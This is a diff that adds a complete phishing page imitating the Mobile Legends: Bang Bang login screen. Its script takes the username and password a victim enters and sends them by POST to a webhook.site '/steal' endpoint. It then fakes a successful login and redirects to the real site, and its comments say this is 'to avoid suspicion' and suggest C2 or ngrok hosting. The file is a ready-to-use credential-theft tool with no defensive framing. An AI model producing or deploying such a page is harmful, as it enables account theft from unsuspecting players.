@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mobile Legends: Bang Bang - Login</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { background: white; padding: 40px; border-radius: 10px; box-shadow: 0 15px 35px rgba(0,0,0,0.1); width: 350px; text-align: center; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #ddd; border-radius: 5px; box-sizing: border-box; }
+        button { width: 100%; padding: 12px; background: #ff6b35; color: white; border: none; border-radius: 5px; font-size: 16px; cursor: pointer; }
+        button:hover { background: #e55a2b; }
+        #message { margin-top: 10px; color: green; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <img src="https://tse4.mm.bing.net/th/id/OIP.MHx_H9hVUhyUQ00SHXqiMwHaE9?rs=1&pid=ImgDetMain&o=7&rm=3" alt="MLBB" style="width: 100px; margin-bottom: 20px;"> <!-- Replace with real MLBB logo URL -->
+        <h2>Login to Mobile Legends</h2>
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="MLBB ID or Username" required>
+            <input type="password" id="password" placeholder="Password" required>
+            <button type="submit">Login</button>
+        </form>
+        <div id="message"></div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            // Send credentials to your server (replace with your endpoint, e.g., webhook or C2)
+            fetch('https://webhook.site/14359eec-989b-436f-99dd-b27b49a73071.com/steal', {  // Use ngrok, webhook.site, or self-hosted for persistence
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ username, password, ip: 'captured', useragent: navigator.userAgent })
+            }).then(() => {
+                document.getElementById('message').textContent = 'Login successful! Redirecting...';
+                // Redirect to real site to avoid suspicion
+                setTimeout(() => { window.location.href = 'https://mlbb.com'; }, 2000);
+            });
+        });
+    </script>
+</body>
+</html>
